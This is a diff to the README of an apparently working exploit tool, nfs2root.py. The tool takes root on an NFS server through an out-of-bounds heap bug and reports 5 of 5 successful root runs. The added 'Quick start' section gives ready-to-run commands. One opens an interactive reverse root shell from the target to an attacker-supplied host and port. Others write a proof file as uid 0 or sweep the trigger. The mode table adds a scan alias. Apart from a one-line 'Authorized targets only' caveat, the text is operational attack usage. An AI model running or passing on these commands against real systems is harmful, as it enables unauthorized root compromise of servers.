@@ -9,6 +9,25 @@ over a single TCP connection to port 2049. Authorized targets only.
 - Measured: **5/5 root runs, 5.1–6.3 s**
   (`experiments/tf2_final_1.jsonl`, `experiments/tf2_merged2_{1..4}.jsonl`).
 
+## Quick start
+
+```sh
+# reverse root shell (interactive, in this terminal)
+# 198.51.100.7 = YOUR address, reachable from the target
+./nfs2root.py 10.0.3.50 --shell-host 198.51.100.7 --shell-port 4444
+
+# proof only: writes <export>/p as uid 0, prints EXPLOIT COMPLETE / ROOT
+./nfs2root.py 10.0.3.50
+
+# vulnerability scan (stage 1 only): sweep the OOB trigger, no root attempt
+./nfs2root.py 10.0.3.50 scan
+```
+
+`--shell-host` must be an address the target can reach; the exploit listens on
+`--shell-port` and relays the shell to you. Do not run `nc` on that port.
+Add `--export /path` when the server exports anything other than
+`/srv/nfs/shared`.
+
 ## Usage
 
 ```sh
@@ -19,7 +38,7 @@ over a single TCP connection to port 2049. Authorized targets only.
 | --- | --- |
 | `exploit` (default) | full chain, writes the proof file |
 | `leak` | stage 1 only: forge a slot, dump the heap over NFS |
-| `trigger` | stage 1 only: sweep the OOB trigger |
+| `trigger` / `scan` | stage 1 only: sweep the OOB trigger |
 | `slideonly` `march` `probe` `bigwin` | internal debug paths |
 
 Defaults assume the export `/srv/nfs/shared` (helper `x`, proof `p`). For any
